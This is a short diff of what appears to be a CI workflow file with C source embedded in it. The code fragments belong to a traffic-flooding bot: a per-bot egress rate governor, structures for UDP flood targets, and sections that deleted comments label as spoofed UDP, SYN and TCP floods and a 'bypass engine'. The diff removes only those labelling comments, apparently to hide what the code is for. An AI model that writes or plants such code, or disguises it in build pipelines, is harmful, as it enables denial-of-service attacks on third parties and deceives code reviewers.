@@ -204,11 +204,6 @@ jobs:
               return m + n;
           }
 
-          /* ── egress governor ──
-             Process-wide token bucket. Every send path calls rate_take() before
-             handing bytes to the kernel, so the cap is per bot, not per thread.
-             g_rate == 0 disables the gate entirely (bypass). */
-
           static atomic_llong g_tokens;
           static long long g_rate;
           static long long g_burst = 4194304;
@@ -241,8 +236,6 @@ jobs:
               }
               return NULL;
           }
-
-          /* ── plain udp / spoofed udp / syn / tcp ── */
 
           typedef struct { int pkt; struct sockaddr_in dst; } uarg_t;
 
@@ -433,10 +426,6 @@ jobs:
               }
               return NULL;
           }
-
-          /* ══════════════════════════════════════════════════════════
-             BYPASS ENGINE — session resumption + aggressive pipelining
-             ══════════════════════════════════════════════════════════ */
 
           typedef struct {
               struct sockaddr_in dst;
